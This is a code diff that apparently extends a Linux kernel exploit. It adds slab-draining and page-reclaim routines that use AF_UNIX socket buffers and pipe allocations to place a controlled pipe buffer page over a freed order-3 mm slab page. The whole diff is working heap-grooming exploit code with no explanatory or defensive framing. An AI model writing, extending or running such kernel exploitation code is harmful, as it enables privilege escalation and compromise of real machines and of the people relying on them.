@@ -20,6 +20,10 @@ static uintptr_t pipe_pre_base;
 static uintptr_t pipe_pre_buddy_base;
 static int pipe_pre_buddy_guard_fd = -1;
 static int pipe_pre_collected;
+#define PIPE_SKB_DRAIN_SOCKS 32
+static int pipe_skb_drain_fds[PIPE_SKB_DRAIN_SOCKS][2];
+static int pipe_skb_drain_count;
+static size_t pipe_skb_drain_messages;
 static int pipe_fds_n[PIPE_N_COUNT][2];
 static int pipe_fds_c[PIPE_C_COUNT][2];
 static int pipe_fds_e[PIPE_E_COUNT][2];
@@ -204,7 +208,8 @@ static int pipe_alloc_order3_probe(struct pipe_order3_state *state,
  * ends of the page, keep adjacent allocations alive, free only the capturing
  * skb, and let the next kmalloc-1k slab take the unmerged order-3 block. */
 static int pipe_stage_exact_order3(uintptr_t base,
-                                   struct pipe_order3_state *state) {
+                                   struct pipe_order3_state *state,
+                                   int *captured_out) {
   int captured = -1;
   int allocated = 0;
   for (int i = 0; i < PIPE_ORDER3_PROBE_MAX; i++) {
@@ -234,14 +239,87 @@ static int pipe_stage_exact_order3(uintptr_t base,
       allocated++;
   }
 
-  close(state->probes[captured].sv[0]);
-  close(state->probes[captured].sv[1]);
-  state->probes[captured].sv[0] = -1;
-  state->probes[captured].sv[1] = -1;
+  *captured_out = captured;
   pr_info("pipe order-3 oracle captured probe=%d allocated=%d guard=%d\n",
           captured, allocated,
           state->probes[guard].sv[0] >= 0 ? guard : -1);
   return 1;
+}
+
+static void pipe_release_order3_capture(struct pipe_order3_state *state,
+                                        int captured) {
+  if (!state || captured < 0)
+    return;
+  if (state->probes[captured].sv[0] >= 0)
+    close(state->probes[captured].sv[0]);
+  if (state->probes[captured].sv[1] >= 0)
+    close(state->probes[captured].sv[1]);
+  state->probes[captured].sv[0] = -1;
+  state->probes[captured].sv[1] = -1;
+}
+
+static void pipe_release_kmalloc_drain(void) {
+  for (int i = 0; i < pipe_skb_drain_count; i++) {
+    if (pipe_skb_drain_fds[i][0] >= 0)
+      close(pipe_skb_drain_fds[i][0]);
+    if (pipe_skb_drain_fds[i][1] >= 0)
+      close(pipe_skb_drain_fds[i][1]);
+    pipe_skb_drain_fds[i][0] = -1;
+    pipe_skb_drain_fds[i][1] = -1;
+  }
+  pipe_skb_drain_count = 0;
+  pipe_skb_drain_messages = 0;
+}
+
+static int pipe_skb_drain_next_socket(void) {
+  if (pipe_skb_drain_count >= PIPE_SKB_DRAIN_SOCKS)
+    return -1;
+  int sv[2] = {-1, -1};
+  if (socketpair(AF_UNIX, SOCK_DGRAM | SOCK_CLOEXEC, 0, sv) != 0)
+    return -1;
+  pipe_skb_drain_fds[pipe_skb_drain_count][0] = sv[0];
+  pipe_skb_drain_fds[pipe_skb_drain_count][1] = sv[1];
+  pipe_skb_drain_count++;
+  return 0;
+}
+
+static size_t pipe_drain_kmalloc_1k(size_t used) {
+  for (size_t i = 0; i < PIPE_DRAIN; i++)
+    alloc_pipe_object(pipe_fds_drain[used++]);
+
+  unsigned char buf[512];
+  memset(buf, 0x41, sizeof(buf));
+  for (int round = 0; round < 8; round++) {
+    long free_objects = kmalloc_1k_free_objects();
+    if (free_objects <= 0)
+      break;
+    size_t need = (size_t)free_objects + 64;
+    size_t sent = 0;
+    while (sent < need) {
+      if (pipe_skb_drain_count == 0 &&
+          pipe_skb_drain_next_socket() != 0)
+        break;
+      int fd = pipe_skb_drain_fds[pipe_skb_drain_count - 1][0];
+      ssize_t n = send(fd, buf, sizeof(buf), MSG_DONTWAIT | MSG_NOSIGNAL);
+      if (n == (ssize_t)sizeof(buf)) {
+        sent++;
+        pipe_skb_drain_messages++;
+        continue;
+      }
+      if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+        if (pipe_skb_drain_next_socket() != 0)
+          break;
+        continue;
+      }
+      break;
+    }
+    if (sent == 0 && pipe_skb_drain_count >= PIPE_SKB_DRAIN_SOCKS)
+      break;
+  }
+  pr_info("controlled pipe kmalloc-1k drained pipes=%zu skbs=%zu sockets=%d free=%ld\n",
+          used, pipe_skb_drain_messages, pipe_skb_drain_count,
+          kmalloc_1k_free_objects());
+  return used;
 }
 
 int precollect_pipe_page_slab(void) {
@@ -277,20 +355,21 @@ static uintptr_t finish_controlled_pipe_buffer_page(void) {
     return 0;
   }
 
-  for (size_t i = 0; i < PIPE_DRAIN; i++)
-    alloc_pipe_object(pipe_fds_drain[i]);
-
   int anchor_fd = -1;
   unsigned long slabs_before = 0;
   if (!release_controlled_mm_slab_page(
           pipe_pre_target_fds, &anchor_fd, &slabs_before))
     return 0;
 
-  if (!pipe_stage_exact_order3(base, order3_state))
+  int captured = -1;
+  if (!pipe_stage_exact_order3(base, order3_state, &captured))
     return 0;
+  pipe_drain_kmalloc_1k(0);
+  pipe_release_order3_capture(order3_state, captured);
 
   for (size_t i = 0; i < PIPE_RECLAIM; i++)
     alloc_pipe_object(pipe_fds_reclaim[i]);
+  pipe_release_kmalloc_drain();
 
   unsigned long slabs_after = controlled_mm_slab_count();
   pr_info("controlled pipe reclaim base=%016zx drain=%d reclaim=%d anchor=%d slabs=%lu->%lu\n",
@@ -322,23 +401,21 @@ static uintptr_t prepare_controlled_pipe_buffer_page_child(void) {
     return 0;
   }
 
-  /* Fill the kmalloc-1k cache with the drain population first. Releasing
-   * the exact mm slab then puts one known order-3 page into the allocator;
-   * the immediately following reclaim-pipe growth can take that page. */
-  for (size_t i = 0; i < PIPE_DRAIN; i++)
-    alloc_pipe_object(pipe_fds_drain[i]);
-
   int anchor_fd = -1;
   unsigned long slabs_before = 0;
   if (!release_controlled_mm_slab_page(
           target_fds, &anchor_fd, &slabs_before))
     return 0;
 
-  if (!pipe_stage_exact_order3(base, order3_state))
+  int captured = -1;
+  if (!pipe_stage_exact_order3(base, order3_state, &captured))
     return 0;
+  pipe_drain_kmalloc_1k(0);
+  pipe_release_order3_capture(order3_state, captured);
 
   for (size_t i = 0; i < PIPE_RECLAIM; i++)
     alloc_pipe_object(pipe_fds_reclaim[i]);
+  pipe_release_kmalloc_drain();
 
   unsigned long slabs_after = controlled_mm_slab_count();
   pr_info("controlled pipe reclaim base=%016zx drain=%d reclaim=%d anchor=%d slabs=%lu->%lu\n",
